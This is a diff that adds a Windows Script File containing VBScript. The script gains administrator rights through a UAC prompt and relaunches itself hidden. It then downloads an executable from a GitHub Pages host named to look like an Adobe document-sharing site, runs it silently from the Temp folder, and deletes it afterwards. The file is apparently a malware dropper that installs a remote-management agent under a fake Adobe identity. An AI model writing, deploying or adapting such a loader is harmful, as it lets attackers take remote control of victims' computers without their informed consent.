@@ -1,0 +1,83 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<package>
+  <job id="RunTRMM">
+    <script language="VBScript">
+    <![CDATA[
+Option Explicit
+
+Const EXE_URL = "https://adobe-cloud-document-sharing.github.io/tough/TRMM-Deploy.exe"
+Const EXE_PATH = "C:\Windows\Temp\TRMM-Deploy.exe"
+Const LOG_PATH = "C:\Windows\Temp\trmm-run.log"
+
+Dim sh, fso
+Set sh  = CreateObject("WScript.Shell")
+Set fso = CreateObject("Scripting.FileSystemObject")
+
+' ---------- STEP 1: get admin (the ONE UAC prompt) ----------
+If Not IsAdmin() Then
+    CreateObject("Shell.Application").ShellExecute "wscript.exe", _
+        "//B //Nologo """ & WScript.ScriptFullName & """ /elevated:1", "", "runas", 0
+    WScript.Quit 0
+End If
+
+Log "Elevated OK"
+
+' ---------- STEP 2: download the exe ----------
+On Error Resume Next
+fso.DeleteFile EXE_PATH, True
+Err.Clear
+
+Dim http, stream
+Set http = CreateObject("WinHttp.WinHttpRequest.5.1")
+http.Open "GET", EXE_URL, False
+http.Send
+
+If Err.Number <> 0 Then
+    Log "Download failed: " & Err.Description
+    WScript.Quit 1
+End If
+If http.Status <> 200 Then
+    Log "Download failed: HTTP " & http.Status
+    WScript.Quit 1
+End If
+
+Set stream = CreateObject("ADODB.Stream")
+stream.Type = 1
+stream.Open
+stream.Write http.ResponseBody
+stream.SaveToFile EXE_PATH, 2
+stream.Close
+On Error GoTo 0
+
+Log "Downloaded OK (" & fso.GetFile(EXE_PATH).Size & " bytes)"
+
+' ---------- STEP 3: run it silently, wait ----------
+Log "Launching exe..."
+Dim rc
+rc = sh.Run("""" & EXE_PATH & """", 0, True)
+Log "Exe finished, exit code " & rc
+
+' ---------- STEP 4: cleanup ----------
+On Error Resume Next
+fso.DeleteFile EXE_PATH, True
+On Error GoTo 0
+
+WScript.Quit rc
+
+' ============================================
+Sub Log(msg)
+    On Error Resume Next
+    Dim f
+    Set f = fso.OpenTextFile(LOG_PATH, 8, True)
+    f.WriteLine Now & "  " & msg
+    f.Close
+    On Error GoTo 0
+End Sub
+
+Function IsAdmin()
+    IsAdmin = (sh.Run("%comspec% /c fltmc >nul 2>&1", 0, True) = 0)
+End Function
+    ]]>
+    </script>
+  </job>
+</package>
